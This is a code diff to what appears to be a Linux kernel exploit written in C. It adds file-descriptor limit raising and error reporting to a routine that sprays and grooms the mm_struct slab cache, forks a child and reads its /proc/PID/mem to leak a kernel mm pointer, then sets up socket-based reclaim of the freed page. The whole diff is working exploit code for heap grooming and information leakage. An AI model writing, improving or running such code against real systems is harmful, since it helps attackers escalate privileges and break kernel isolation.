@@ -532,6 +532,19 @@ static gl_word ks_solve_mm(void) {
     return 0;
 }
 
+static void gl_reclaim_raise_nofile(unsigned want) {
+    struct rlimit rl;
+    if (getrlimit(RLIMIT_NOFILE, &rl))
+        return;
+    rlim_t need = (rlim_t)want * 2u + 2048u;
+    if (rl.rlim_cur >= need)
+        return;
+    rlim_t target = rl.rlim_max == RLIM_INFINITY ? need
+                                                  : (need < rl.rlim_max ? need : rl.rlim_max);
+    rl.rlim_cur = target;
+    setrlimit(RLIMIT_NOFILE, &rl);
+}
+
 static int open_child_mem(pid_t pid) {
     char path[64];
     snprintf(path, sizeof(path), "/proc/%d/mem", pid);
@@ -650,13 +663,16 @@ static gl_word ks_forced_mm(void) {
 }
 
 static int prepare_reclaimed_page(void) {
+    gl_reclaim_raise_nofile(RECLAIM_PAGES + 512u);
     const unsigned prep_n = 32 * MM_OBJS;
     const unsigned spray_n = (1 + MM_PARTIALS) * MM_OBJS;
     int *prep = calloc(prep_n, sizeof(*prep));
     int *spray = calloc(spray_n, sizeof(*spray));
     int pre[MM_OBJS_MAX - 1], post[MM_OBJS_MAX];
-    if (!prep || !spray)
+    if (!prep || !spray) {
+        bad("cannot allocate reclaim holder tables, errno %d", errno);
         return 0;
+    }
     g_reclaim_lifo = (g_profile.exploit.reclaim_lifo && MM_SLAB_SIZE <= 0x1000u);
     pin_core(CONSUMER_CORE);
     if (g_reclaim_lifo)
@@ -664,40 +680,56 @@ static int prepare_reclaimed_page(void) {
     else
         info("shaping the mm_struct cache");
     for (unsigned i = 0; i < prep_n; i++)
-        if ((prep[i] = alloc_held_mm()) < 0)
+        if ((prep[i] = alloc_held_mm()) < 0) {
+            bad("mm holder prep %u failed, errno %d", i, errno);
             return 0;
+        }
     for (unsigned i = 0; i < spray_n; i++)
-        if ((spray[i] = alloc_held_mm()) < 0)
+        if ((spray[i] = alloc_held_mm()) < 0) {
+            bad("mm holder spray %u failed, errno %d", i, errno);
             return 0;
+        }
 
     size_t arena_sz = (size_t)KS_TEST_PAGES * KS_PAGE;
     ks_state = mmap(0, KS_PAGE, PROT_READ | PROT_WRITE, MAP_SHARED | MAP_ANONYMOUS, -1, 0);
     ks_arena = mmap(0, arena_sz, PROT_READ | PROT_WRITE,
                     MAP_PRIVATE | MAP_ANONYMOUS | MAP_NORESERVE, -1, 0);
-    if (ks_state == MAP_FAILED || ks_arena == MAP_FAILED)
+    if (ks_state == MAP_FAILED || ks_arena == MAP_FAILED) {
+        bad("leak arena mmap failed, errno %d", errno);
         return 0;
+    }
     memset(ks_state, 0, KS_PAGE);
 
     for (unsigned i = 0; i < MM_OBJS - 1; i++)
-        if ((pre[i] = alloc_held_mm()) < 0)
+        if ((pre[i] = alloc_held_mm()) < 0) {
+            bad("mm holder pre %u failed, errno %d", i, errno);
             return 0;
+        }
     pid_t leak = fork();
     if (leak == 0)
         ks_find_collisions_child();
-    if (leak < 0)
+    if (leak < 0) {
+        bad("leak child fork failed, errno %d", errno);
         return 0;
+    }
     while (!ks_state->started)
         sched_yield();
     int leak_raw_fd = open_child_mem(leak);
-    if (leak_raw_fd < 0)
+    if (leak_raw_fd < 0) {
+        bad("cannot open leak child mem, errno %d", errno);
         return 0;
+    }
     int leak_fd = fcntl(leak_raw_fd, F_DUPFD_CLOEXEC, 512);
     close(leak_raw_fd);
-    if (leak_fd < 0)
+    if (leak_fd < 0) {
+        bad("cannot duplicate leak child mem fd, errno %d", errno);
         return 0;
+    }
     for (unsigned i = 0; i < MM_OBJS; i++)
-        if ((post[i] = alloc_held_mm()) < 0)
+        if ((post[i] = alloc_held_mm()) < 0) {
+            bad("mm holder post %u failed, errno %d", i, errno);
             return 0;
+        }
     waitpid(leak, 0, 0);
     gl_word leaked_mm = ks_forced_mm();
     if (leaked_mm) {
@@ -721,8 +753,10 @@ static int prepare_reclaimed_page(void) {
     info("mm is slot %u of %u in its %u byte slab",
          (uint32_t)((leaked_mm - page_base) / g_mm_obj_size), MM_OBJS, MM_SLAB_SIZE);
     pin_core(CONSUMER_CORE);
-    if (!setup_socket_reclaim(page_base))
+    if (!setup_socket_reclaim(page_base)) {
+        bad("cannot set up reclaim sockets, errno %d", errno);
         return 0;
+    }
 
     if (g_reclaim_lifo) {
         for (unsigned i = 0; i < spray_n; i++)
@@ -748,8 +782,10 @@ static int prepare_reclaimed_page(void) {
             sched_yield();
     }
 
-    if (!launch_socket_reclaim())
+    if (!launch_socket_reclaim()) {
+        bad("reclaim spray failed, errno %d", errno);
         return 0;
+    }
 
     (void)prep;
     (void)spray;
